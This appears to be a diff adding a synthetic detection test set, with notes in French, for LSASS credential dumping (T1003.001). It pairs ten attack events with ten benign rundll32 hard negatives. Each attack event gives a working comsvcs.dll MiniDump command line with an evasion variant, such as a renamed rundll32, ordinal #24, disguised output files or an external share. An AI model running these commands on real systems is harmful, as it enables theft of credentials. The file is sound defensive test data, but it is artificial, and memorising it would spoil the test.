@@ -1,0 +1,240 @@
+- id: t1003_001_lsass-test3-a1
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Copie de LSASS par comsvcs vers un dossier public.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe comsvcs.dll, MiniDump 1148 C:\Users\Public\Videos\v.bin full'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\e.durand
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a2
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'MiniDump vers un dossier systeme peu surveille, lance par PowerShell.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: '"C:\Windows\system32\rundll32.exe" C:\Windows\system32\comsvcs.dll,MiniDump 540 C:\Windows\System32\spool\drivers\color\c.dat full'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\adm_sbenali
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a3
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'rundll32 copie sous le nom svchelp.exe, ordinal 24 de comsvcs.'
+  event:
+    Image: C:\Users\Public\Libraries\svchelp.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'svchelp.exe C:\Windows\System32\comsvcs.dll,#24 912 C:\Windows\Temp\kb.tmp full'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\r.amrani
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a4
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'rundll32 renomme dans un dossier qui imite Contoso.'
+  event:
+    Image: C:\ProgramData\Contoso\upd.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'C:\ProgramData\Contoso\upd.exe comsvcs.dll MiniDump 868 C:\ProgramData\Contoso\upd.log full'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ykhalil
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a5
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Compte de sauvegarde vole, sortie dans D:\Backup, mais memoire LSASS copiee.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'RunDll32.exe "C:\Windows\System32\COMSVCS.DLL",MiniDump 1260 "D:\Backup\lsa_1260.dmp" full'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\svc_backup
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a6
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Sortie vers un partage externe dont le nom contient un mot interne.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll,#24 776 \\sauvegarde.corp.local.example.net\drop$\l.bin full'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_rlopez
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a7
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Lance par WMI sous le compte systeme, fichier dans LogFiles.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump 1316 C:\Windows\System32\LogFiles\WMI\w.etl full'
+    ParentImage: C:\Windows\System32\wbem\WmiPrvSE.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_001_lsass-test3-a8
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Lance depuis wscript, fichier nomme comme un rapport de plantage.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: '"rundll32.exe" "comsvcs.dll",MiniDump 1004 "C:\Users\k.benjelloun\AppData\Local\CrashDumps\app_crash.dmp" full'
+    ParentImage: C:\Windows\System32\wscript.exe
+    User: CORP\k.benjelloun
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-a9
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Parent de deploiement habituel, mais MiniDump vers un faux journal CCM.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll,MiniDump 692 C:\Windows\CCM\Logs\ccmlsa.log full'
+    ParentImage: C:\Windows\CCM\CcmExec.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_001_lsass-test3-a10
+  split: test3
+  kind: attack
+  source: synthetic
+  note: 'Compte de deploiement vole, sortie sur le serveur interne de deploiement.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'RUNDLL32.EXE COMSVCS.DLL,#24 820 \\deploy01\apps\logs\r.tmp full'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\svc_deploy
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-n1
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Ouverture du panneau souris par un employe.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL main.cpl'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\m.tazi
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n2
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Ouverture de la liste des programmes installes.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL appwiz.cpl,,0'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\s.alami
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n3
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Ouverture dun document sur un serveur interne de la fiche.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\url.dll,FileProtocolHandler \\srv-apps.corp.local\docs\guide.pdf'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\n.zahra
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n4
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Nettoyage de pilotes par un administrateur.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\pnpclean.dll,RunDLL_PnpClean /DRIVERS /MAXCLEAN'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_kbennani
+    IntegrityLevel: High
+- id: t1003_001_lsass-test3-n5
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Installation dun pilote depuis un dossier Program Files.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\setupapi.dll,InstallHinfSection DefaultInstall 132 "C:\Program Files\Contoso\Support\drv.inf"'
+    ParentImage: C:\Windows\System32\msiexec.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_001_lsass-test3-n6
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Impression dune page HTML locale.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\mshtml.dll,PrintHTML "C:\Users\l.fassi\Documents\devis.html"'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\l.fassi
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n7
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Mise en veille du poste.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\powrprof.dll,SetSuspendState 0,1,0'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\h.lamrani
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n8
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Ouverture du dossier des polices.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe C:\Windows\System32\shell32.dll,SHHelpShortcuts_RunDLL FontsFolder'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\i.chraibi
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n9
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Le support ouvre un certificat sur son bureau.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe cryptext.dll,CryptExtOpenCER C:\Users\helpdesk01\Desktop\corp-ca.cer'
+    ParentImage: C:\Windows\explorer.exe
+    User: CORP\helpdesk01
+    IntegrityLevel: Medium
+- id: t1003_001_lsass-test3-n10
+  split: test3
+  kind: hard_negative
+  source: synthetic
+  note: 'Agent de sauvegarde de la fiche qui enregistre son module de cliche.'
+  event:
+    Image: C:\Windows\System32\rundll32.exe
+    OriginalFileName: RUNDLL32.EXE
+    CommandLine: 'rundll32.exe "C:\Program Files\Contoso Backup\cbhelper.dll",RegisterSnapshotProvider'
+    ParentImage: C:\Program Files\Contoso Backup\agent.exe
+    User: CORP\svc_backup
+    IntegrityLevel: System
